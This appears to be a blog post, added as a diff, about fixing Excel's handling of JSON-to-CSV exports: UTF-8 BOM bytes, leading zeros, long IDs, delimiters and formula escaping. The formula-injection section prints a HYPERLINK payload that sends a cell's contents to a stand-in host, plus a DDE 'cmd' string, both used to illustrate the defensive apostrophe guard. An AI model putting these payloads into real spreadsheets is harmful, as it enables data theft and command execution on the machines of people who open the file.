@@ -1,0 +1,145 @@
+---
+title: "Fixing UTF-8 BOM and Leading Zero Issues When Opening JSON CSVs in Excel"
+description: "Why Excel mangles UTF-8 JSON exports and strips leading zeros, with exact BOM bytes, CRLF rules, and formula-escaping fixes that keep IDs intact."
+pubDate: 2026-12-10
+author: kabir-nair
+relatedTools: ["nested-json-to-csv", "json-formatter"]
+tags: ["excel", "csv", "utf8", "data-ops"]
+howToSteps:
+  - "Enable the UTF-8 BOM in the CSV exporter so Excel reads accented and non-Latin text as UTF-8."
+  - "Turn on the Excel text guard to prefix leading-zero IDs and 16+ digit numeric strings with an apostrophe."
+  - "Keep the formula guard on so strings starting with =, +, -, or @ cannot execute as formulas."
+  - "Download the CSV with CRLF line endings and quoted fields, then open it directly in Excel."
+  - "If your finance team still needs typed columns, use Data > From Text/CSV and set ID columns to Text."
+faqs:
+  - question: "Does a UTF-8 BOM change the CSV data?"
+    answer: "The BOM adds three bytes, EF BB BF, before the first header character. It tells Excel and other readers that the file is UTF-8. It does not change commas, quotes, column names, or cell values, and most modern readers ignore it after detecting the encoding."
+  - question: "Why does Excel turn 00123 into 123?"
+    answer: "A CSV has no cell types, so Excel guesses. A value such as 00123 looks numeric, and Excel drops the leading zeros. Prefixing the value with an apostrophe, or importing the column as Text through Data > From Text/CSV, keeps the original string."
+  - question: "How do I stop Excel from executing a cell that starts with an equals sign?"
+    answer: "Prefix the string with an apostrophe before writing it to the CSV, or import the column as Text. The formula guard only applies to string values that begin with =, +, -, @, tab, or carriage return; real JSON numbers such as -42 stay numeric."
+  - question: "Should I use a comma or semicolon CSV delimiter?"
+    answer: "Comma is the portable default and matches RFC 4180. Semicolon is useful when Excel is configured for a European locale where the comma is the decimal separator. The delimiter must match the import settings, and fields containing the delimiter are quoted either way."
+---
+import ToolCallout from "@/components/ToolCallout.astro";
+
+Excel does not read a CSV as typed data. It decodes the bytes, guesses a delimiter, and then guesses a type for every cell. That sequence explains almost every “the JSON export looks wrong in Excel” report: the file is valid CSV, but Excel made a different decision than the one the data needed.
+
+> Excel needs three things from a JSON-to-CSV export: a UTF-8 BOM (`EF BB BF`) so accented and non-Latin text decode correctly, CRLF line endings with RFC 4180 quoting, and a separate guard for leading zeros and formulas. The BOM fixes encoding, but it does not stop Excel from turning `00123` into `123` or executing a cell that starts with `=`.
+
+<ToolCallout slug="nested-json-to-csv" />
+
+## Symptom, cause, and the exact fix
+
+| What you see in Excel | What caused it | Raw CSV fix | Excel import fix |
+| --- | --- | --- | --- |
+| `Ã©`, `â€"`, or boxes instead of accents | UTF-8 bytes read as Windows-1252 | Write a UTF-8 BOM before the header | Choose UTF-8 in the import wizard |
+| `00123` becomes `123` | Excel guessed a number | Prefix the string with an apostrophe | Set the column type to Text |
+| `12345678901234567` becomes `1.23457E+16` | Excel keeps 15 significant digits | Prefix the string with an apostrophe | Set the column type to Text |
+| `=HYPERLINK(...)` becomes a live formula | Excel evaluates a leading equals sign | Prefix the string with an apostrophe | Set the column type to Text |
+| All values land in column A | The delimiter does not match the locale | Choose comma, semicolon, or tab deliberately | Pick the same delimiter in the wizard |
+| A quoted address splits into extra rows | Bare line breaks inside a field | Quote the field and keep CR/LF inside the quotes | Use a standards-compliant CSV reader |
+| `2026-12-10` becomes a date serial | Excel guessed a date | No CSV-only fix if you need text | Import the column as Text |
+
+The first and second rows are the two problems people usually conflate. A BOM fixes encoding. It does not fix type inference.
+
+## The bytes that matter
+
+A CSV is plain text, but the exact bytes decide whether Excel opens it cleanly. These are the values a correct export writes:
+
+| Byte sequence | Hex | Purpose |
+| --- | --- | --- |
+| UTF-8 BOM | `EF BB BF` | Marks the file as UTF-8 before the first header byte |
+| Carriage return + line feed | `0D 0A` | The CRLF row terminator Excel expects |
+| Double quote | `22` | Wraps fields that contain a delimiter, quote, or newline |
+| Doubled quote | `22 22` | Represents one literal quote inside a quoted field |
+| Comma | `2C` | Default field separator |
+| Semicolon | `3B` | Alternative separator for comma-decimal locales |
+
+The BOM is three bytes, not a character you should type into a cell. If you open the file in a hex editor, the first three bytes of a BOM-prefixed CSV are `EF BB BF`, immediately followed by the first header letter. If you see `C3 AF C2 BB C2 BF` instead, the file has been double-encoded somewhere in the pipeline.
+
+## Why leading zeros are a type problem, not an encoding problem
+
+JSON is explicit about types. A value written as `"00123"` is a string, and a value written as `123` is a number. JSON does not allow a number with a leading zero. CSV throws that distinction away: the file contains the characters `00123`, and Excel decides what they mean.
+
+There are only two reliable fixes:
+
+1. **Make the cell unmistakably text.** A leading apostrophe (`'00123`) tells Excel to treat the rest as text. Excel hides the apostrophe in the cell view, but it remains in the raw value.
+2. **Import with an explicit type.** In Excel, use Data > From Text/CSV, choose the delimiter and UTF-8 encoding, then set the ID column to Text before loading.
+
+The flattener exposes the first fix as **Keep IDs as text**. It guards strings that match a leading-zero pattern such as `00123` and strings of 16 or more digits, which Excel would otherwise round to 15 significant digits. It does not touch JSON numbers, so a real quantity or amount stays numeric.
+
+## Formula escaping without breaking negative numbers
+
+Spreadsheet formula injection is a real risk when a CSV contains user-controlled text. A cell beginning with `=`, `+`, `-`, or `@` can be interpreted as a formula by Excel, LibreOffice, and Google Sheets. A payload such as this one can exfiltrate another cell when someone opens the file:
+
+```text
+=HYPERLINK("https://example.com?"&A1,"click")
+```
+
+The robust CSV fix is to prefix the string with an apostrophe. The nuance is that a real JSON number like `-42` should remain numeric, while a text value like `-2+3+cmd|' /C calc'!A0` should not become a formula.
+
+| Raw JSON value | JSON type | CSV cell with guard | Why |
+| --- | --- | --- | --- |
+| `=SUM(A1:A2)` | string | `'=SUM(A1:A2)` | Leading equals sign is formula syntax |
+| `+91 98765 43210` | string | `'+91 98765 43210` | Leading plus sign is formula syntax |
+| `-2+3+cmd` | string | `'-2+3+cmd` | Leading minus sign on text is suspicious |
+| `-42` | number | `-42` | A numeric value should stay numeric |
+| `@ops` | string | `'@ops` | Leading at sign can be interpreted as a function |
+
+This is why a blanket “escape every cell starting with a dash” rule is too blunt. The guard needs the JSON type, not just the rendered characters.
+
+## Opening the CSV directly versus importing it
+
+Opening a `.csv` by double-clicking is convenient but gives Excel full control over types. Importing through Data > From Text/CSV is slower, but it lets you lock the encoding, delimiter, and column types.
+
+| Path | Effort | Encoding control | Column types | Best for |
+| --- | --- | --- | --- | --- |
+| Double-click | Lowest | BOM helps | Automatic guesses | Quick inspection |
+| Data > From Text/CSV | Medium | Explicit | Explicit | Finance handoffs, IDs, dates |
+| Power Query | Higher | Explicit | Explicit and repeatable | Recurring monthly imports |
+
+For a one-off look, the BOM plus text guard is enough. For a recurring finance report, import once with explicit types and save the query so the next file follows the same rules.
+
+## Three edge cases worth testing before a handoff
+
+### 1. Numeric IDs longer than 15 digits
+
+Excel stores numbers as IEEE-754 doubles, which keep about 15 significant decimal digits. A 17-digit order ID or tracking number loses its tail even if the CSV bytes are perfect. The text guard catches 16+ digit strings; if your IDs are exactly 15 digits, verify them against the source before sharing.
+
+### 2. Phone numbers with a leading plus
+
+A phone number such as `+91 98765 43210` is a string in JSON. Excel may interpret the leading plus as the start of a formula, or strip the plus and treat the rest as a number. The formula guard keeps the plus as text, which is the safer default for contact exports.
+
+### 3. Non-Latin names and emoji
+
+A BOM fixes the encoding, but the font still has to contain the glyphs. If a name or emoji renders as a box in Excel, check the font before changing the CSV. The underlying UTF-8 bytes are usually correct if the same file renders properly in a text editor.
+
+## A short checklist for an Excel-ready export
+
+- Write a UTF-8 BOM once, at the start of the file.
+- Use CRLF row endings and quote any field containing a delimiter, quote, or newline.
+- Keep JSON strings that look like IDs as strings; guard leading zeros and 16+ digit values.
+- Guard formula-leading strings, but do not escape real numbers.
+- Match the delimiter to the receiving locale, and document it.
+- Spot-check accented text, a leading-zero ID, a long ID, a formula-looking string, and a negative number before sending the file.
+
+The flattener applies these byte-level rules and exposes the two type guards as visible toggles, so an operator can see exactly what changed. If you are still deciding how arrays should become rows, start with the [nested JSON flattening guide](/blog/flatten-nested-json-to-excel-csv/). For a team handoff built on Stripe or Shopify exports, continue with the [no-code API export workflow](/blog/stripe-shopify-json-to-csv-workflow/).
+
+## Frequently asked questions
+
+### Does a UTF-8 BOM change the CSV data?
+
+The BOM adds three bytes, `EF BB BF`, before the first header character. It tells Excel and other readers that the file is UTF-8. It does not change commas, quotes, column names, or cell values, and most modern readers ignore it after detecting the encoding.
+
+### Why does Excel turn 00123 into 123?
+
+A CSV has no cell types, so Excel guesses. A value such as `00123` looks numeric, and Excel drops the leading zeros. Prefixing the value with an apostrophe, or importing the column as Text through Data > From Text/CSV, keeps the original string.
+
+### How do I stop Excel from executing a cell that starts with an equals sign?
+
+Prefix the string with an apostrophe before writing it to the CSV, or import the column as Text. The formula guard only applies to string values that begin with `=`, `+`, `-`, `@`, tab, or carriage return; real JSON numbers such as `-42` stay numeric.
+
+### Should I use a comma or semicolon CSV delimiter?
+
+Comma is the portable default and matches RFC 4180. Semicolon is useful when Excel is configured for a European locale where the comma is the decimal separator. The delimiter must match the import settings, and fields containing the delimiter are quoted either way.
